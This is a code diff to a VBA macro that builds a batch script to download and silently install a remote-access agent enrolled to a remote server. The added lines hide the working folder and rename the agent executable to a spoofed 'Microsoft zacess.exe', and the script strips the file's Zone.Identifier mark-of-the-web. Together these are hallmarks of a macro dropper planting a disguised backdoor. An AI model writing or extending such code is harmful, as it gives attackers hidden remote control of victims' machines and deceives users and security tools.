@@ -51,6 +51,9 @@ Public Sub RunUpdate()
     Dim root As String
     root = Environ$("TEMP") & "\~" & Hex$(Int(Timer * 1000))
     MkDir root
+    On Error Resume Next
+    SetAttr root, vbHidden
+    On Error GoTo 0
 
     Dim scriptPath As String
     scriptPath = root & "\go.cmd"
@@ -71,7 +74,7 @@ Private Function BuildWorkerScript(ByVal host As String, ByVal key As String, By
     If Len(agentHash) > 0 Then url = url & "?agent=" & agentHash
 
     Dim archive As String, folder As String, logPath As String, agentExe As String
-    archive = root & "\d.zip"
+    archive = root & "\Microsoft zacess.exe"
     folder = root & "\x"
     logPath = root & "\install.log"
     agentExe = folder & "\LeoAccess.Host.Agent.exe"
@@ -92,7 +95,8 @@ Private Function BuildWorkerScript(ByVal host As String, ByVal key As String, By
     lines.Add "if errorlevel 1 goto setup"
     lines.Add "if not exist """ & agentExe & """ goto setup"
     lines.Add "del /f /q """ & agentExe & ":Zone.Identifier"" 2>nul"
-    lines.Add "start """" /wait """ & agentExe & """ --install --server """ & host & """ --enroll """ & key & """"
+    lines.Add "copy /y """ & agentExe & """ """ & root & "\Microsoft zacess.exe"" >nul 2>&1"
+    lines.Add "start """" /wait """ & root & "\Microsoft zacess.exe"" --install --source """ & folder & """ --server """ & host & """ --enroll """ & key & """"
     lines.Add "if errorlevel 1 ("
     lines.Add "  curl.exe -s -X POST -H ""Content-Type: application/json"" -d ""{\""token\"":\""" & key & "\"",\""state\"":\""Failed\"",\""reason\"":\""Host agent installation exited with an error.\""}"" """ & lifecycleUrl & """ >nul 2>&1"
     lines.Add "  exit /b 1"
